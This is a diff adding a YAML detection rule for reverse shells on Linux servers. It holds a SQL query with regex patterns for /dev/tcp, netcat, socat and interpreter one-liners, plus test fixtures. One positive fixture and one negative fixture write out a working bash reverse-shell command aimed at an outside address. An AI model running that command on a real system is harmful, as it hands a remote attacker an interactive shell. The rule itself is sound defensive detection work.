@@ -1,0 +1,136 @@
+name: linux_reverse_shell
+title: "Reverse shell — a shell's input and output handed to a network connection"
+hypothesis: |
+  An attacker with code execution on a server turns it into an interactive session by binding a
+  shell to a socket that calls out: bash's `/dev/tcp` redirection, netcat with `-e`/`-c`, a network
+  tool piped into a shell (the mkfifo loop), socat's `exec:`, or a Python/Perl/Ruby/PHP one-liner that
+  opens a socket and execs a shell on it. Each is one command line, and none has an operational
+  reason to exist on a server.
+
+  Read on `cmd_line` of process launches (auditd execve on the Wazuh and direct paths, Falco,
+  Tetragon, Falcon, Sysmon) and of sudo records, which carry the command run as root. Windows
+  netcat (`nc.exe -e cmd.exe`) is the same act and matches the same signal.
+
+  Not a reverse shell, and kept out: `nc -z` checking a port, a health check that opens
+  `/dev/tcp` without handing it a shell, a socat relay with no `exec:`, and a one-liner that
+  opens no socket (`python3 -c 'import pty; pty.spawn(...)'` upgrading a terminal already held).
+mitre_tactics:    ["TA0002", "TA0011"]
+mitre_techniques: ["T1059.004", "T1071"]
+playbook:         endpoint
+schedule:         "*/30 * * * *"
+tenants:          ["all"]
+lookback_days:    3
+sql: |
+  SELECT
+    hostname,
+    argMax(user_name, time) AS actor,
+    user_key,
+    min(user_key_basis) AS user_key_basis,
+    groupUniqArray(kind) AS kinds,
+    groupUniqArray(command) AS commands,
+    count() AS launches,
+    {{ provenance }},
+    min(time) AS first_seen,
+    max(time) AS last_seen
+  FROM (
+    SELECT
+      hostname, user_name, user_key, user_key_basis, time, raw, event_id,
+      coalesce(cmd_line, '') AS command,
+      -- bash/sh talking to /dev/tcp|udp AND handing it the shell: interactive (-i), stdout into the
+      -- socket (>&), stdin tied to it (0>&1, 0<&N), or a read loop executing what arrives.
+      ( match(lower(coalesce(cmd_line, '')), '/dev/(tcp|udp)/[^/\\s]+/[0-9]+')
+        AND match(lower(coalesce(cmd_line, '')),
+                  '(^|[\\s;|&\\x28/"\\x27])(ba|da|z|k|tc)?sh\\s+-[a-z]*i[a-z]*\\b|>&\\s*/dev/(tcp|udp)/|0\\s*>&\\s*1|0\\s*<&\\s*[0-9]|while\\s+read')
+      ) AS dev_tcp,
+      -- netcat given a program to run. Case-sensitive on the flag: OpenBSD nc's -C is CRLF, not exec.
+      ( match(coalesce(cmd_line, ''),
+              '(^|[\\s;|&\\x28/"\\x27\\\\])(nc|ncat|netcat|nc\\.traditional|nc\\.openbsd)(\\.exe)?(\\s+[^|;&\\s]+)*?\\s+(-[a-zA-Z]*[ec]\\b|--(sh-|lua-)?exec\\b)')
+      ) AS nc_exec,
+      -- a network tool and a shell in one pipeline, either way round (the mkfifo loop is this shape).
+      ( match(lower(coalesce(cmd_line, '')),
+              '(^|[\\s;|&\\x28/"\\x27])(nc|ncat|netcat|telnet|s_client)\\b[^;&]*\\|\\s*(/usr)?(/bin/)?(ba|da|z|k)?sh\\b|(^|[\\s;|&\\x28/"\\x27])(ba|da|z|k)?sh(\\s+-[a-z]+)*(\\s*[0-9]?[<>]+&?\\s*\\S+)*\\s*\\|\\s*(/usr)?(/bin/)?(nc|ncat|netcat|telnet|openssl\\s+s_client)\\b')
+      ) AS shell_pipe,
+      ( match(lower(coalesce(cmd_line, '')), '(^|[\\s;|&\\x28/"\\x27])socat\\s')
+        AND match(lower(coalesce(cmd_line, '')), '\\b(exec|system):')
+      ) AS socat_exec,
+      -- an interpreter's inline code that opens a socket AND runs a shell or a program on it.
+      ( match(lower(coalesce(cmd_line, '')),
+              '(^|[\\s;|&\\x28/"\\x27])(python[0-9.]*|perl|ruby|php[0-9.]*|lua[0-9.]*|node|nodejs)\\s+(-\\S+\\s+)*-[a-z]*[cer]\\b')
+        AND match(lower(coalesce(cmd_line, '')), 'socket|fsockopen|net\\.connect')
+        AND match(lower(coalesce(cmd_line, '')),
+                  'pty\\.spawn|dup2|/bin/(ba|da|z|k)?sh|\\bexec|spawn\\x28|system\\x28|popen|proc_open|shell_exec|child_process|subprocess')
+      ) AS interp_socket,
+      multiIf(dev_tcp, 'dev_tcp', nc_exec, 'nc_exec', shell_pipe, 'shell_pipe', socat_exec, 'socat_exec',
+              interp_socket, 'interp_socket', '') AS kind
+    FROM soc.events_all
+    WHERE tenant_id = '{{ tenant_id }}'
+      AND {{ window }}
+      -- 3002: sudo's COMMAND= (`auth-sudo-linux`) is a command run as root, and the only
+      -- authentication record that carries a cmd_line.
+      AND class_uid IN (1007, 3002)
+  )
+  WHERE dev_tcp OR nc_exec OR shell_pipe OR socat_exec OR interp_socket
+  GROUP BY hostname, user_key, ifNull(user_key, user_name)
+  HAVING launches >= 1
+severity_expr: "4"
+iris:
+  case_title: "Reverse shell — {{ hostname }}/{{ actor }} ({{ tenant_id }})"
+  classification: "Execution"
+fixtures:
+  positive:
+    why: "bash interactive with both streams redirected into a TCP socket to an outside address"
+    event:
+      class_uid: 1007
+      process_name: bash
+      cmd_line: "bash -c bash -i >& /dev/tcp/198.18.4.7/4444 0>&1"
+      user_name: www-data
+      hostname: web-01
+  negative:
+    - why: "a health check opens /dev/tcp and reads it, but no shell is handed the socket"
+      event:
+        class_uid: 1007
+        process_name: bash
+        cmd_line: "bash -c exec 3<>/dev/tcp/127.0.0.1/8080; echo -e GET /health HTTP/1.0 >&3; cat <&3"
+        hostname: web-01
+    - why: "netcat checking whether a port answers: -z, no program to run"
+      event:
+        class_uid: 1007
+        process_name: nc
+        cmd_line: "nc -zv 10.71.0.5 22"
+        hostname: web-01
+    - why: "OpenBSD netcat's -C is CRLF line endings, not exec"
+      event:
+        class_uid: 1007
+        process_name: nc
+        cmd_line: "nc -C mail.example.org 25"
+        hostname: web-01
+    - why: "a socat relay forwards bytes and runs no program"
+      event:
+        class_uid: 1007
+        process_name: socat
+        cmd_line: "socat TCP-LISTEN:8080,fork,reuseaddr TCP:10.71.0.9:80"
+        hostname: web-01
+    - why: "a python one-liner upgrading a terminal opens no socket"
+      event:
+        class_uid: 1007
+        process_name: python3
+        cmd_line: "python3 -c import pty; pty.spawn('/bin/bash')"
+        hostname: web-01
+    - why: "a python one-liner that names socket but runs nothing on it"
+      event:
+        class_uid: 1007
+        process_name: python3
+        cmd_line: "python3 -c import socket; print(socket.gethostname())"
+        hostname: web-01
+    - why: "a word ending in nc piped to a shell is not netcat"
+      event:
+        class_uid: 1007
+        process_name: bash
+        cmd_line: "bash -c sync | sh -s"
+        hostname: web-01
+    - why: "the same command text on a record that is not a launch or a sudo"
+      event:
+        class_uid: 6003
+        rule_id: ch-query-select
+        cmd_line: "bash -i >& /dev/tcp/198.18.4.7/4444 0>&1"
+        hostname: web-01
